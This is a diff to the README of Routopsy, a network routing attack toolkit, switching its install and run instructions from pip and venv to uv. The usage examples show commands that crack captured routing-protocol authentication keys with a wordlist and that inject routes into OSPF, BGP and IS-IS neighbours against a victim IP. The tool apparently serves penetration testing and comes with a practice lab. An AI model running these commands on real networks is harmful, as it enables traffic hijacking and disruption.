@@ -39,7 +39,7 @@ needed to install it.
 
 ```bash
 sudo apt update
-sudo apt install -y python3 python3-pip python3-venv gcc python3-dev iptables docker.io docker-cli
+sudo apt install -y gcc python3-dev iptables docker.io docker-cli
 ```
 
 > On Debian 13 (trixie) the `docker.io` package ships only the daemon — install
@@ -47,24 +47,33 @@ sudo apt install -y python3 python3-pip python3-venv gcc python3-dev iptables do
 
 ## Install
 
+Routopsy is packaged with a `pyproject.toml` and a pinned `uv.lock`, so
+[uv](https://docs.astral.sh/uv/) sets up a reproducible environment in one step
+(no manual venv). [Install uv](https://docs.astral.sh/uv/getting-started/installation/),
+then:
+
 ```bash
 cd routopsy-toolkit
-python3 -m venv .venv
-source .venv/bin/activate
-pip install -r requirements.txt
+uv sync            # creates .venv and installs the exact locked dependencies
 ```
 
-Dependencies are pinned in [`requirements.txt`](requirements.txt) to versions
-verified to install and import on current Python (netifaces 0.11.0,
+This also installs a `routopsy` console command into the environment. Dependencies
+are pinned in [`pyproject.toml`](pyproject.toml) / `uv.lock` (netifaces 0.11.0,
 scapy 2.8.0, netaddr 1.3.0, docker 7.2.0, pyroute2 0.9.7, colorama 0.4.6).
+
+Prefer pip? `pip install .` from `routopsy-toolkit/` works too.
 
 ## Usage
 
-Run as root (route/iptables manipulation and raw sockets require it):
+Run as root (route/iptables manipulation and raw sockets require it). `uv run`
+executes the installed `routopsy` command inside the project environment:
 
 ```bash
-sudo .venv/bin/python main.py --interface <iface> [options]
+sudo -E uv run routopsy --interface <iface> [options]
 ```
+
+(`sudo -E` preserves your environment so `uv` is found and the project venv is
+used. Equivalently: `sudo .venv/bin/routopsy --interface <iface> …`.)
 
 | Flag | Description |
 |------|-------------|
@@ -113,10 +122,10 @@ into the session the scanner had to skip.
 
 ```bash
 # Live: capture authenticated traffic on an interface and crack it
-sudo .venv/bin/python main.py --crack --interface eth0 --wordlist rockyou.txt --scan-timeout 25
+sudo -E uv run routopsy --crack --interface eth0 --wordlist rockyou.txt --scan-timeout 25
 
 # Offline: crack a pcap you already have
-sudo .venv/bin/python main.py --crack --pcap capture.pcap --wordlist rockyou.txt
+sudo -E uv run routopsy --crack --pcap capture.pcap --wordlist rockyou.txt
 ```
 
 For a key that isn't in your wordlist, export the hashes to a GPU rig with
@@ -124,7 +133,7 @@ For a key that isn't in your wordlist, export the hashes to a GPU rig with
 (OSPF/RIP), `tcp-md5` (BGP), `hsrp` and `eigrp` (IS-IS has no John format):
 
 ```bash
-sudo .venv/bin/python main.py --crack --pcap capture.pcap --john hashes.txt
+sudo -E uv run routopsy --crack --pcap capture.pcap --john hashes.txt
 john --format=net-md5 --wordlist=rockyou.txt hashes.txt
 ```
 
@@ -135,19 +144,19 @@ A ready-made practice lab with authenticated OSPF/RIP/IS-IS/BGP speakers is in
 
 ```bash
 # Scan for vulnerable OSPF speakers on eth0
-sudo .venv/bin/python main.py --interface eth0 --protocol ospf --scan
+sudo -E uv run routopsy --interface eth0 --protocol ospf --scan
 
 # Inject a route for 10.0.0.0/8 via a weaponised OSPF router
-sudo .venv/bin/python main.py --interface eth0 --protocol ospf --inject 10.0.0.0/8
+sudo -E uv run routopsy --interface eth0 --protocol ospf --inject 10.0.0.0/8
 
 # Inject a prefix into an unauthenticated BGP peer
-sudo .venv/bin/python main.py --interface eth0 --protocol bgp --inject 203.0.113.0/24 --target <victim-ip>
+sudo -E uv run routopsy --interface eth0 --protocol bgp --inject 203.0.113.0/24 --target <victim-ip>
 
 # Inject into an unauthenticated IS-IS domain
-sudo .venv/bin/python main.py --interface eth0 --protocol isis --inject 10.44.44.0/24 --target <victim-ip>
+sudo -E uv run routopsy --interface eth0 --protocol isis --inject 10.44.44.0/24 --target <victim-ip>
 
 # Clean up afterwards
-sudo .venv/bin/python main.py --interface eth0 --clean
+sudo -E uv run routopsy --interface eth0 --clean
 ```
 
 ## Practice lab
